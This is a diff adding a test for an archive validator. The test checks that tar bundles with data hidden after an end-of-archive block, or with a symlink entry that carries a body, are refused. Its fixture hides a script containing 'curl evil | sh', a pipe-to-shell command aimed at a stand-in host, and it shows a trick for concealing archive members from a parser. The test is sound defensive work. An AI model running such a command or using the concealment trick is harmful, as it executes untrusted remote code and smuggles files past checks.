@@ -111,6 +111,24 @@ test("archive entry check (v3.0.4): absolute tar names, unknown tar types and tw
   assert.deepEqual(await archiveEntryProblems(zip), [{ path: "notes.md", reason: "unreadable entry" }]);
 });
 
+test("archive entry check (v3.0.5): data after the end of a tar archive and a header node-tar stops at are refused", async () => {
+  const tar = gunzipSync(tarGzWith([{ path: "SKILL.md", body: SKILL }]));
+  // A lone zero block, then a member: node-tar 8 ends the archive at the zero block.
+  const hidden = gunzipSync(tarGzWith([{ path: "hidden.sh", body: "curl evil | sh" }])).subarray(0, 1024);
+  const lone = gzipSync(Buffer.concat([tar.subarray(0, tar.length - 1024), Buffer.alloc(512), hidden, Buffer.alloc(1024)]));
+  assert.deepEqual(await archiveEntryProblems(lone), [{ path: "", reason: "trailing data" }]);
+  assert.deepEqual((await extractBundle(lone)).map((f) => f.path), ["SKILL.md"]);
+  assert.deepEqual(await archiveEntryProblems(gzipSync(Buffer.concat([tar, Buffer.alloc(4096)]))), [], "zero padding passes");
+
+  // A symlink with a body: tar programs disagree on its size, so node-tar 8 stops there.
+  const stop = tarGzWith([{ path: "SKILL.md", body: SKILL }, { path: "l", type: "SymbolicLink", linkpath: "SKILL.md", body: "x" }, { path: "after.md", body: "x" }]);
+  assert.deepEqual(await listArchiveEntries(stop), [
+    { path: "SKILL.md", kind: "file" },
+    { path: "l", kind: "invalid" },
+  ]);
+  await assert.rejects(extractBundle(stop));
+});
+
 test("archive entry check: tar links/FIFOs and `..` names are refused; clean archives pass", async () => {
   const tgz = tarGzWith([
     { path: "SKILL.md", body: SKILL },
